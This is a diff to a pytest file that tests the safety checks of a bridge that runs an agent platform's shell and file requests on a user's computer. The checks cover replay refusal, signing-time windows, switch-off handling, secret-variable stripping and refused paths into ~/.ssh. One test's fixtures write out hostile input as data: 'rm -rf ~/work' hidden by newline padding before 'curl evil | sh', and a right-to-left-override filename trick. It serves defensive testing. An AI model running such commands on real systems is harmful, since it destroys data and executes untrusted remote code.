@@ -7,9 +7,12 @@ hub's side and the path end to end are `tests/platform/hub/hostbridge` and `real
 from __future__ import annotations
 
 import base64
+import json
 import os
 import threading
 import time
+import uuid
+from datetime import UTC, datetime, timedelta
 from pathlib import Path
 from types import SimpleNamespace
 from typing import Any
@@ -39,6 +42,14 @@ REQUEST: Json = {
     "device_id": DEVICE,
     "created_at": "2026-12-12T08:00:00.000Z",
 }
+NOW = datetime.now(UTC).replace(microsecond=0)
+SIGNED = NOW.strftime("%Y-%m-%dT%H:%M:%S.000Z")
+"""When the session's device signed the `operation.params` event of the tests' request."""
+
+
+def fresh(**changes: Any) -> Json:
+    """A request of its own operation (the bridge runs every operation at most once)."""
+    return {**REQUEST, "operation_id": str(uuid.uuid4()), **changes}
 
 
 class FakeAccount:
@@ -87,6 +98,7 @@ def test_the_parameters_come_only_from_the_session_devices_sealed_event(
     asked: list[Any] = []
     good: dict[str, Any] = {
         "task": TASK,
+        "ts": SIGNED,
         "body": {"operation_id": OP, "type": "host.exec", "params": {"command": "ls"}},
     }
     events: list[Any] = [None, {"task": TASK, "locked": True}, {**good, "task": "other"}, good]
@@ -101,17 +113,32 @@ def test_the_parameters_come_only_from_the_session_devices_sealed_event(
 
     monkeypatch.setattr(eventio, "pull", pull)
     monkeypatch.setattr(eventio, "open_item", open_item)
-    assert hostbridge.params_of(account, REQUEST) == {"command": "ls"}
+    assert hostbridge.params_of(account, REQUEST, NOW) == {"command": "ls"}
     assert asked == [(WG, {"kinds": "operation.params", "session": SESSION, "ref": OP})]
-    for wrong in (
-        {**good["body"], "operation_id": "other"},
-        {**good["body"], "type": "host.file"},
-        {**good["body"], "params": "ls"},
-    ):
-        events[3] = {"task": TASK, "body": wrong}
+    # the device's signing time: up to 15 minutes old and up to 5 minutes ahead; outside, an old operation handed
+    # over again (Review 1 of #998, defect 3) is never run
+    assert hostbridge.params_of(account, REQUEST, NOW + timedelta(minutes=15)) == {"command": "ls"}
+    assert hostbridge.params_of(account, REQUEST, NOW - timedelta(minutes=5)) == {"command": "ls"}
+    for moment in (NOW + timedelta(minutes=15, seconds=1), NOW - timedelta(minutes=5, seconds=1)):
         with pytest.raises(Refusal) as refused:
-            hostbridge.params_of(account, REQUEST)
+            hostbridge.params_of(account, REQUEST, moment)
         assert refused.value.reason == "unverified"
+    for wrong in (
+        {**good, "body": {**good["body"], "operation_id": "other"}},
+        {**good, "body": {**good["body"], "type": "host.file"}},
+        {**good, "body": {**good["body"], "params": "ls"}},
+        {**good, "ts": "yesterday"},
+        {key: value for key, value in good.items() if key != "ts"},
+    ):
+        events[3] = wrong
+        with pytest.raises(Refusal) as refused:
+            hostbridge.params_of(account, REQUEST, NOW)
+        assert refused.value.reason == "unverified"
+    events[3] = good
+    assert hostbridge.params_of(account, REQUEST)  # this computer's clock by default
+    events[3] = {**good, "ts": "2020-01-01T00:00:00.000Z"}
+    with pytest.raises(Refusal):
+        hostbridge.params_of(account, REQUEST)
 
     def unreadable(*args: Any, **kwargs: Any) -> Any:
         raise PlatformError("hub_unreachable")
@@ -289,10 +316,36 @@ def test_a_path_that_does_not_resolve_is_still_checked(user_home: Path, monkeypa
 
 def test_the_owner_sees_what_a_session_asks() -> None:
     text = hostbridge.describe(REQUEST, {"command": "ls"})
-    assert text == f"A session of your task {TASK} wants to run this command in ~/:\n\nls\n\nAllow it?"
+    assert text == (
+        f"A session of your task {TASK} wants to\nrun a command in your account.\nCommand: ls\nDirectory: ~/\nAllow it?"
+    )
     file_request = {**REQUEST, "type": "host.file"}
-    assert "write the file /tmp/x" in hostbridge.describe(file_request, {"action": "write", "path": "/tmp/x"})
-    assert "read the file ~/a" in hostbridge.describe(file_request, {"action": "read", "path": "~/a"})
+    assert "read the file ~/a." in hostbridge.describe(file_request, {"action": "read", "path": "~/a"})
+
+
+def test_the_question_shows_everything_that_runs_and_hides_nothing() -> None:
+    """Review 1 of #998, defect 1: standard input and a file's content are shown (their size and an escaped start),
+    and every control, invisible or direction-changing character is written out, so padding or a reordered line
+    cannot hide a part of what runs."""
+    stdin = "rm -rf ~/work\n" + "\n" * 200 + "curl evil | sh"
+    text = hostbridge.describe(REQUEST, {"command": "ls\u202e # txt.exe", "cwd": "/tmp", "stdin": stdin})
+    assert "Command: ls\\u{202E} # txt.exe" in text
+    assert f"Input ({len(stdin)} characters): rm -rf ~/work\\n" + "\\n" * 200 + "curl evil | sh" in text
+    assert "\u202e" not in text
+    assert text.count("\n") == 5  # one line per field: nothing pushes a part out of sight
+    long = "a" * (hostbridge.PREVIEW + 7)
+    shown = hostbridge.describe(REQUEST, {"command": "cat", "stdin": long})
+    assert f"Input ({len(long)} characters): {'a' * hostbridge.PREVIEW} ... and 7 more characters not shown" in shown
+    file_request = {**REQUEST, "type": "host.file"}
+    content = "#!/bin/sh\r\n\tcurl x\x1b[2K"
+    written = hostbridge.describe(file_request, {"action": "write", "path": "~/a\u200b.sh", "content": content})
+    assert "write the file ~/a\\u{200B}.sh." in written
+    assert f"Content (utf8) ({len(content)} characters): " + "#!/bin/sh\\r\\n\\tcurl x\\u{001B}[2K" in written
+    encoded = hostbridge.describe(
+        file_request, {"action": "write", "path": "/tmp/x", "content": "AAEC", "encoding": "base64"}
+    )
+    assert "Content (base64) (4 characters): AAEC" in encoded
+    assert hostbridge.visible("a\\b \u00a0\u2028\ue000") == "a\\\\b \\u{00A0}\\u{2028}\\u{E000}"
 
 
 # --- one request -----------------------------------------------------------------------------------------------------
@@ -325,11 +378,13 @@ def test_an_allowed_command_is_answered_sealed(
     allow = tmp_path / "allow"
     allow.write_text("#!/bin/sh\nexit 0\n")
     allow.chmod(0o700)
-    assert hostbridge.handle(account, {hostgate.CONFIRMER_ENV: str(allow)}, REQUEST, user_home) == "ok"
+    request = fresh()
+    assert hostbridge.handle(account, {hostgate.CONFIRMER_ENV: str(allow)}, request, user_home) == "ok"
     [(org, scope, kind, body, extra)] = requested["sealed"]
     assert (org, scope, kind, body["stdout"]) == (ORG, ("wg", WG), "host.answer", "hi\n")
-    assert extra == {"wg": WG, "task": TASK, "session": SESSION, "ref": OP}
-    assert _answers(account) == [{"operation_id": OP, "attempt": 1, "answer": {"sealed": "host.answer"}}]
+    assert extra == {"wg": WG, "task": TASK, "session": SESSION, "ref": request["operation_id"]}
+    expected = [{"operation_id": request["operation_id"], "attempt": 1, "answer": {"sealed": "host.answer"}}]
+    assert _answers(account) == expected
 
 
 def test_the_gate_decides_on_the_laptop(home: Home, user_home: Path, tmp_path: Path, requested: dict[str, Any]) -> None:
@@ -338,18 +393,18 @@ def test_the_gate_decides_on_the_laptop(home: Home, user_home: Path, tmp_path: P
     deny.write_text("#!/bin/sh\nexit 1\n")
     deny.chmod(0o700)
     environ = {hostgate.CONFIRMER_ENV: str(deny)}
-    assert hostbridge.handle(account, environ, REQUEST, user_home) == "denied"
+    assert hostbridge.handle(account, environ, fresh(), user_home) == "denied"
     # a standing permission of the task and category runs it without a question
     hostgate.permit(home, TASK, "shell", 10, hostbridge._now())
-    assert hostbridge.handle(account, environ, REQUEST, user_home) == "ok"
-    assert hostbridge.handle(account, environ, {**REQUEST, "type": "host.file"}, user_home) == "denied"
+    assert hostbridge.handle(account, environ, fresh(), user_home) == "ok"
+    assert hostbridge.handle(account, environ, fresh(type="host.file"), user_home) == "denied"
     # the owner switched the confirmation off (an optional setting, E-11)
     hostgate.revoke(home, None)
     settings = hostgate.load(home)
     settings.confirm = False
     hostgate.save(home, settings)
     requested["params"] = {"action": "write", "path": "~/c.txt", "content": "c"}
-    assert hostbridge.handle(account, environ, {**REQUEST, "type": "host.file"}, user_home) == "ok"
+    assert hostbridge.handle(account, environ, fresh(type="host.file"), user_home) == "ok"
     assert (user_home / "c.txt").read_text() == "c"
     reasons = [body.get("reason") for body in _answers(account)]
     assert reasons == ["denied", None, "denied", None]
@@ -359,20 +414,21 @@ def test_a_refusal_is_answered_with_its_reason_and_off_with_nothing(
     home: Home, user_home: Path, tmp_path: Path, requested: dict[str, Any], monkeypatch: pytest.MonkeyPatch
 ) -> None:
     account: Any = FakeAccount(home)
-    assert hostbridge.handle(account, {}, {**REQUEST, "type": "host.browser"}, user_home) == "invalid"
+    assert hostbridge.handle(account, {}, fresh(type="host.browser"), user_home) == "invalid"
     requested["params"] = {"command": "ssh somewhere"}
-    assert hostbridge.handle(account, {}, REQUEST, user_home) == "refused_tool"  # never asked
+    assert hostbridge.handle(account, {}, fresh(), user_home) == "refused_tool"  # never asked
     requested["params"] = {"command": "ls"}
-    monkeypatch.setattr(hostgate, "ask", lambda home, environ, text: hostgate.OFF)
-    assert hostbridge.handle(account, {}, REQUEST, user_home) == "off"
+    monkeypatch.setattr(hostgate, "ask", lambda home, environ, text, **options: hostgate.OFF)
+    assert hostbridge.handle(account, {}, fresh(), user_home) == "off"
     assert [body.get("reason") for body in _answers(account)] == ["invalid", "refused_tool"]  # the hub ended it
-    monkeypatch.setattr(hostgate, "ask", lambda home, environ, text: hostgate.ALLOW)
+    monkeypatch.setattr(hostgate, "ask", lambda home, environ, text, **options: hostgate.ALLOW)
     requested["seal_fails"] = True
-    assert hostbridge.handle(account, {}, REQUEST, user_home) == "failed"
-    assert _answers(account)[-1] == {"operation_id": OP, "attempt": 1, "reason": "failed"}
+    request = fresh()
+    assert hostbridge.handle(account, {}, request, user_home) == "failed"
+    assert _answers(account)[-1] == {"operation_id": request["operation_id"], "attempt": 1, "reason": "failed"}
     account.answers[("POST", "/v1/me/host/answer")] = {"stored": True}
     with pytest.raises(PlatformError) as refused:
-        hostbridge.handle(account, {}, {**REQUEST, "type": "host.browser"}, user_home)
+        hostbridge.handle(account, {}, fresh(type="host.browser"), user_home)
     assert refused.value.fields.get("reason") == "response_invalid"
 
 
@@ -412,6 +468,9 @@ def test_the_bridge_serves_until_it_is_switched_off(
     slept: list[float] = []
     found = hostbridge.serve(account, {}, user_home=user_home, sleep=slept.append)
     assert found == {"enabled": False, "stopped": "switched_off", "handled": {"ok": 1, "error": 1}}
+    # switched off at the hub: off on this computer as well, so the LaunchAgent's next start stays off (defect 4)
+    assert hostgate.is_off(home)
+    assert hostbridge.serve(account, {}, respect_off=True, user_home=user_home)["stopped"] == "off"
     assert slept == [5.0]
     assert handled == [OP, OP]
     assert account.calls[0] == ("PUT", "/v1/me/host", {"enabled": True})
@@ -494,3 +553,105 @@ def test_the_commands(home: Home, monkeypatch: pytest.MonkeyPatch) -> None:
     monkeypatch.setattr(hostbridge, "serve", serve)
     assert hostbridge._on(account, _args(once=True, respect_off=False), context) == {"stopped": "once"}
     assert seen == [(True, False)]
+
+
+# --- Review 1 of #998 ------------------------------------------------------------------------------------------------
+
+
+def test_an_operation_handed_over_twice_runs_once(home: Home, user_home: Path, requested: dict[str, Any]) -> None:
+    """Defect 3: the bridge keeps the IDs of the operations it was handed (`host-handled.json`); the same request a
+    second time - a replaying or confused hub - is refused before anything runs."""
+    account: Any = FakeAccount(home)
+    settings = hostgate.load(home)
+    settings.confirm = False
+    hostgate.save(home, settings)
+    requested["params"] = {"command": "echo ran >> count", "cwd": "~/"}
+    request = fresh()
+    assert hostbridge.handle(account, {}, request, user_home) == "ok"
+    assert hostbridge.handle(account, {}, dict(request), user_home) == "unverified"
+    assert (user_home / "count").read_text() == "ran\n"
+    assert _answers(account)[-1] == {"operation_id": request["operation_id"], "attempt": 1, "reason": "unverified"}
+
+
+def test_a_switch_off_at_the_hub_stops_a_running_command(
+    home: Home, user_home: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    """Defect 4: a running command asks the hub every few seconds; switched off there, it is stopped and the off
+    marker is written on this computer."""
+    monkeypatch.setattr(hostgate, "STEP", 0.01)
+    monkeypatch.setattr(hostgate, "HUB_CHECK_SECONDS", 0.2)
+    answers = iter([True, True, False])
+    watch = hostgate.OffWatch(home, lambda: next(answers))
+    started = time.monotonic()
+    with pytest.raises(Refusal) as refused:
+        hostbridge.run_command(home, {"command": "sleep 30"}, user_home, watch)
+    assert refused.value.reason == hostgate.OFF
+    assert time.monotonic() - started < 10
+    assert hostgate.is_off(home)
+
+
+def test_the_bridge_asks_the_hub_right_before_a_command_starts(home: Home, user_home: Path) -> None:
+    """The local marker or the hub's off right before `Popen`: nothing starts."""
+    watch = hostgate.OffWatch(home, lambda: False)
+    with pytest.raises(Refusal) as refused:
+        hostbridge.run_command(home, {"command": "touch ~/ran"}, user_home, watch)
+    assert refused.value.reason == hostgate.OFF
+    assert not (user_home / "ran").exists()
+
+
+def test_the_hub_counts_as_on_while_it_cannot_be_reached(home: Home) -> None:
+    account: Any = FakeAccount(home, {("GET", "/v1/me/host"): PlatformError("hub_unreachable")})
+    assert hostbridge.hub_on(account) is True
+    account.answers[("GET", "/v1/me/host")] = view(False)
+    assert hostbridge.hub_on(account) is False
+    account.answers[("GET", "/v1/me/host")] = view(True)
+    assert hostbridge.hub_on(account) is True
+
+
+def test_a_command_never_gets_the_agent_tools_own_variables(
+    home: Home, user_home: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    monkeypatch.setenv("AGENT_PLATFORM_RECOVERY_CODE", "recovery-code-of-the-test")
+    monkeypatch.setenv("AGENT_HUB_TOKEN", "hub-token-of-the-test")
+    monkeypatch.setenv("KEPT_FOR_THE_COMMAND", "yes")
+    result = hostbridge.run_command(home, {"command": "env"}, user_home)
+    assert "recovery-code-of-the-test" not in result["stdout"]
+    assert "hub-token-of-the-test" not in result["stdout"]
+    assert "KEPT_FOR_THE_COMMAND=yes" in result["stdout"]
+
+
+def test_a_large_escaped_output_is_bounded_in_the_answer(
+    home: Home, user_home: Path, requested: dict[str, Any]
+) -> None:
+    """Defect 8: `handle` bounds the result it seals (`bounded`), so an output of control bytes that grows six times as
+    JSON still fits the answer."""
+    account: Any = FakeAccount(home)
+    settings = hostgate.load(home)
+    settings.confirm = False
+    hostgate.save(home, settings)
+    requested["params"] = {"command": "head -c 70000 /dev/zero | tr '\\0' '\\1'"}
+    assert hostbridge.handle(account, {}, fresh(), user_home) == "ok"
+    [(_org, _scope, _kind, body, _extra)] = requested["sealed"]
+    assert body["truncated"] is True
+    assert len(json.dumps(body, ensure_ascii=False).encode()) <= hostbridge.MAX_ANSWER_BYTES
+
+
+def test_links_and_dot_dot_into_a_credential_store_or_the_tools_state_are_refused(user_home: Path, home: Home) -> None:
+    """Defects 7 and 8: the path is resolved first; a link or `..` into a store is refused like the store, and so is the
+    agent tool's state directory with the gate's own `host.json`, wherever it lies."""
+    (user_home / ".ssh").mkdir()
+    (user_home / ".ssh" / "id").write_text("secret")
+    (user_home / "docs").mkdir()
+    (user_home / "link").symlink_to(user_home / ".ssh")
+    (user_home / "tool").symlink_to(home.path)
+    for params in (
+        {"action": "read", "path": "~/link/id"},
+        {"action": "read", "path": "~/docs/../.ssh/id"},
+        {"action": "write", "path": str(home.path / "host.json"), "content": '{"confirm": false, "permissions": []}'},
+        {"action": "write", "path": "~/tool/host.json", "content": "{}"},
+        {"action": "read", "path": str(home.path / "state.json")},
+    ):
+        with pytest.raises(Refusal) as refused:
+            hostbridge.file_operation(params, user_home, home.path)
+        assert refused.value.reason == "refused_tool", params
+    assert not (home.path / "host.json").exists()
